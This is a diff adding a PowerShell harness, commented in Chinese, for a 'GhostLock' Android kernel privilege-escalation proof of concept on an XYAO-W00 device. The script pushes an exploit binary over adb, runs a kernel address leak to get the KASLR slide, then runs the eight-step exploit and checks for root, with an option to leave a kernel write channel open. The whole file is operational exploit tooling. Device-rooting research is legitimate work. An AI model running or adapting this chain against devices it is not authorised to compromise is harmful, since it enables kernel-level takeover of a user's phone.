@@ -1,0 +1,46 @@
+#!/usr/bin/env pwsh
+# XYAO-W00 GhostLock 移植 —— PoC #1：跑完 8 步后仅做权限查验并退出
+# 用法（PowerShell 7）:  pwsh -File .\scripts\poc-check.ps1 [-Serial 序列号] [-KeepLeak]
+#   设备：默认 $env:ANDROID_SERIAL（或 -Serial）；都不给时 adb 自动选唯一设备
+#   -KeepLeak：不还原残留的内核写通道（默认会把 user/admin_reserve_kbytes 等 ctl_table 还原）
+# 注意：每个 boot 只能跑一次；失败后设备会离线，需要手动重启再试。
+param([string]$Serial = '', [switch]$KeepLeak)
+chcp 65001 | Out-Null
+[Console]::OutputEncoding = [System.Text.Encoding]::UTF8
+$OutputEncoding = [System.Text.Encoding]::UTF8
+$ErrorActionPreference = 'Stop'
+$root = Split-Path -Parent $PSScriptRoot
+$name = 'xyaw00-poc-check'
+$bin  = Join-Path $root "bin\$name"
+$logdir = Join-Path $root 'logs'
+New-Item -ItemType Directory -Force -Path $logdir | Out-Null
+
+if (-not $Serial) { $Serial = $env:ANDROID_SERIAL }
+$adbArgs = @(); if ($Serial) { $adbArgs = @('-s', $Serial) }
+
+$st = (& adb devices | Out-String)
+if ($Serial) { $online = $st -match ([regex]::Escape($Serial) + '\s+device') } else { $online = $st -match '\sdevice\s' }
+if (-not $online) { Write-Host '[-] 设备不在线 (adb devices)'; exit 1 }
+
+$md5 = (Get-FileHash -LiteralPath $bin -Algorithm MD5).Hash.ToLower()
+& adb @adbArgs push $bin "/data/local/tmp/$name" | Out-Null
+& adb @adbArgs shell "chmod 755 /data/local/tmp/$name"
+$dev = (& adb @adbArgs shell "md5sum /data/local/tmp/$name" | Out-String)
+if ($dev -notmatch $md5) { Write-Host "[-] md5 不一致: $dev"; exit 1 }
+Write-Host "[*] push OK  md5=$md5"
+
+$o = (& adb @adbArgs shell "LEAK_ONLY=1 /data/local/tmp/$name" | Out-String)
+if ($o -notmatch '\(0x([0-9a-fA-F]+) B\)') { Write-Host '[-] LEAK 失败'; Write-Host $o; exit 1 }
+$slide = $Matches[1]
+Write-Host "[*] slide = 0x$slide"
+
+$ts  = Get-Date -Format 'yyyyMMdd-HHmmss'
+$log = Join-Path $logdir "poc-check-$ts.log"
+Write-Host '[*] 跑 XYAO_POC_CHECK=1 ...'
+$kl = if ($KeepLeak) { 'XYAO_KEEP_LEAK=1 ' } else { '' }
+$out = (& adb @adbArgs shell "${kl}XYAO_POC_CHECK=1 SLIDE=0x$slide /data/local/tmp/$name" 2>&1 | Out-String)
+$out | Set-Content -Path $log -Encoding utf8
+$out -split '\r?\n' | Where-Object { $_ -match 'XYAO-PROGRESS|XYAO_POC_CHECK|\[check\]|Root By GhostLock' } | ForEach-Object { $_.TrimEnd() }
+if ($out -match 'XYAO_POC_CHECK: PASS') { Write-Host "[+] PASS  -- log: $log"; exit 0 }
+Write-Host "[-] 没看到 PASS（多半是随机失败，设备会离线）-- log: $log"
+exit 2
